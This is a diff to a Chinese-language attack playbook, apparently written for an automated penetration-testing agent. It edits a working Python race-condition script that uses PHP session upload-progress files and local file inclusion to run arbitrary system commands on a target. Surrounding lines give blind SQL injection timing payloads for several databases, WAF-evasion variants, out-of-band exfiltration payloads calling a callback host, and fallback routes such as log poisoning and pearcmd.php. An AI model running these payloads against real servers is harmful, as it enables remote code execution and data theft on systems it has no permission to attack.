@@ -62,16 +62,17 @@ LFI 有包含点但无文件上传落盘路径时的补链顺序：① `php://fi
 延时 oracle 判定：`batch_probe fuzz_payloads` 并发投方言载荷观察耗时聚类——MySQL `SLEEP(5)`/`BENCHMARK(5000000,MD5(1))`、PostgreSQL `pg_sleep(5)`、MSSQL `WAITFOR DELAY '0:0:5'`、Oracle `dbms_pipe.receive_message(('a'),5)`、SQLite `randomblob(200000000)`；WAF 拦关键字用等价写法 `SLEEP(5)/*'/*x*/'*/`、`sleep(5)` 大小写、`sleep\0(5)`。自动化骨架（`python_exec`、`save_name` 复用）：httpx AsyncClient 单会话顺序测（延时函数禁并发，防干扰计时），每字符 ASCII 二分 7 请求，基线耗时先测 3 次取均值，`t>基线+4s` 判真；网络抖动大时改条件布尔盲注（回显差异）优先。无回显无延时的完全盲注走 `callback_listener` DNS/HTTP 外带（Windows `xp_dirtree '\\<回调>\a'`、MySQL `LOAD_FILE(CONCAT('\\\\',(SELECT pwd),'.<回调>\\x'))` 需 SMB，Linux 环境用 `INTO OUTFILE` 写到可 HTTP 读路径）。成功判定：耗时差异稳定可提取数据；3 轮计时无规律排除改布尔。
 
 ## LFI session upload_progress 有界条件竞争（PHP_SESSION_UPLOAD_PROGRESS race LFI tmp sess script skeleton）
-- **触发信号/前置条件**：已确认 LFI 包含点、`session.upload_progress.enabled=On`（须由 `phpinfo` 或源码证实，禁止默认假设）且 `/tmp/sess_<PHPSESSID>` 可读；LFI 参数名（`page/file/path`）与 session 路径先用 `php://filter` 读源码确认。session 文件在请求结束即清空，手工单次 `curl` 几乎必败。
-- **真实依赖**：`python_exec`、已装 `httpx` 与 Python 标准库 `threading/time`；`save_name` 固化脚本，会话可复用 `http_client` 同名罐 Cookie。
-- **参数化 payload**：`<TARGET>`、`<LFI_PATH>`、`<UPLOAD_PATH>`、`<SID>`、`<COMMAND>` 均按目标替换；写入字段 `PHP_SESSION_UPLOAD_PROGRESS=<?php system('<COMMAND>'); echo 'X_MARKER';?>`，Cookie 为 `PHPSESSID=<SID>`。单端点无上传点时，可对任意 multipart POST 接口投递该字段。
-- **可执行步骤**：写线程向 `<UPLOAD_PATH>` 循环 POST multipart，读线程并发请求 `<LFI_PATH>?page=/tmp/sess_<SID>`；共享 `Event` 命中即停，并同时设置 25 秒 deadline 与每线程最多 200 次上限：
+- **触发信号/前置条件**：已确认 LFI 包含点、`session.upload_progress.enabled=On`（须由 `phpinfo` 或源码证实，禁止默认假设）且 `/tmp/sess_<PHPSESSID>` 可读；先用 `php://filter` 确认实际 LFI 参数名与 session 路径。session 文件在请求结束即清空，手工单次 `curl` 几乎必败。
+- **真实依赖**：`python_exec`、已装 `httpx` 与标准库 `threading/time`；`save_name` 固化脚本，会话可复用 `http_client` 同名罐 Cookie。
+- **参数化 payload**：`<TARGET>`、`<LFI_PATH>`、`<UPLOAD_PATH>`、`<SID>`、`<LFI_PARAM>`、`<COMMAND>`、`<EXPECTED_OR>` 均按目标替换；`<EXPECTED_OR>` 是命令成功时应产生的可区分输出。写入字段 `PHP_SESSION_UPLOAD_PROGRESS=<?php echo 'X_MARKER_BEGIN'; system('<COMMAND>'); echo 'X_MARKER_END';?>`，Cookie 为 `PHPSESSID=<SID>`。
+- **可执行步骤**：写线程向 `<UPLOAD_PATH>` 循环 POST multipart；读线程以 `params={LFI_PARAM: "/tmp/sess_" + SID}` 并发包含 session。共享 `Event` 命中即停，并设置 25 秒 deadline、每线程 200 次与有界 join：
 ```python
 import threading, time, httpx
 BASE, UPLOAD, LFI, SID = "<TARGET>", "<UPLOAD_PATH>", "<LFI_PATH>", "<SID>"
-COMMAND = "<COMMAND>"
+LFI_PARAM, COMMAND, EXPECTED_OR = "<LFI_PARAM>", "<COMMAND>", "<EXPECTED_OR>"
+BEGIN, END = "X_MARKER_BEGIN", "X_MARKER_END"
 hit = threading.Event(); deadline = time.monotonic() + 25
-payload = "<?php system('" + COMMAND + "'); echo 'X_MARKER';?>"
+payload = "<?php echo 'X_MARKER_BEGIN'; system('" + COMMAND + "'); echo 'X_MARKER_END';?>"
 def writer():
     for _ in range(200):
         if hit.is_set() or time.monotonic() >= deadline: break
@@ -84,19 +85,26 @@ def reader():
     for _ in range(200):
         if hit.is_set() or time.monotonic() >= deadline: break
         try:
-            r = httpx.get(BASE + LFI + "?page=/tmp/sess_" + SID,
+            r = httpx.get(BASE + LFI, params={LFI_PARAM: "/tmp/sess_" + SID},
                 cookies={"PHPSESSID": SID}, timeout=3)
-            if "X_MARKER" in r.text:
-                print(r.text); hit.set(); break
+            start = r.text.find(BEGIN)
+            end = r.text.find(END, start + len(BEGIN)) if start >= 0 else -1
+            if start >= 0 and end > start:
+                output = r.text[start + len(BEGIN):end].strip()
+                if output and EXPECTED_OR in output and COMMAND not in output:
+                    print(r.text); hit.set(); break
         except httpx.HTTPError: pass
-threads = [threading.Thread(target=writer) for _ in range(4)] + [threading.Thread(target=reader) for _ in range(6)]
+threads = [threading.Thread(target=writer, daemon=True) for _ in range(4)] + [threading.Thread(target=reader, daemon=True) for _ in range(6)]
 for t in threads: t.start()
-for t in threads: t.join()
+for t in threads:
+    remaining = deadline - time.monotonic()
+    if remaining <= 0: break
+    t.join(timeout=min(1.0, remaining))
 print("RACE_HIT=" + str(hit.is_set()))
 ```
-- **成功 oracle**：`RACE_HIT=True` 且真实目标响应同时含 `X_MARKER` 与 `<COMMAND>` 的新输出；固化最小参数并独立重放一次后再提交。只有字段回显、旧缓存响应或 `RACE_HIT=False` 不算成功。
-- **失败判定/假阳性排除**：先以 `<COMMAND>` 为 `printf X_CONTROL` 验证命令上下文，再以无 LFI 或错误 SID 作负对照；`X_MARKER` 只证明预期代码路径，必须与独立命令输出共同判定，排除页面自回显。
-- **止损边界**：总 deadline 25 秒、每线程 200 次、单请求 3 秒、`python_exec timeout_sec<=30`；到时或异常率持续升高立即停，禁止通过加线程、长 sleep 或取消上限续试。
+- **成功 oracle**：`RACE_HIT=True` 仅当起止标记均存在且顺序正确、标记间命令输出非空、输出包含 `<EXPECTED_OR>` 且不包含 `<COMMAND>` 字面量；同时满足后才可固化参数并独立重放。字段回显、只有静态标记、错误顺序或 `RACE_HIT=False` 均不算成功。
+- **失败判定/假阳性排除**：以错误 SID 作负对照；只回显 payload/`system('<COMMAND>')`、只有 `X_MARKER_BEGIN/END` 或缺少 `<EXPECTED_OR>` 时必须不命中。连接异常先按环境失败处理，不能当竞态策略失败。
+- **止损边界**：总 deadline 25 秒、每线程 200 次、单请求 3 秒、daemon 线程与 `join(timeout=min(1.0, remaining))`，`python_exec timeout_sec<=30`；到时禁止加线程、长 sleep 或取消上限续试。
 - **回退路径**：无 `session.upload_progress` 时转 `/proc/self/fd/N`、日志投毒、`pearcmd.php`；有 LFI 但无法竞态时转 `php://filter` 读源码/配置、其他上传落点或鉴权逻辑，并记录 `tried/observed/excluded`。
 
 ## 单包末字节竞态同步骨架（single packet last byte race TOCTOU raw socket race_burst barrier）
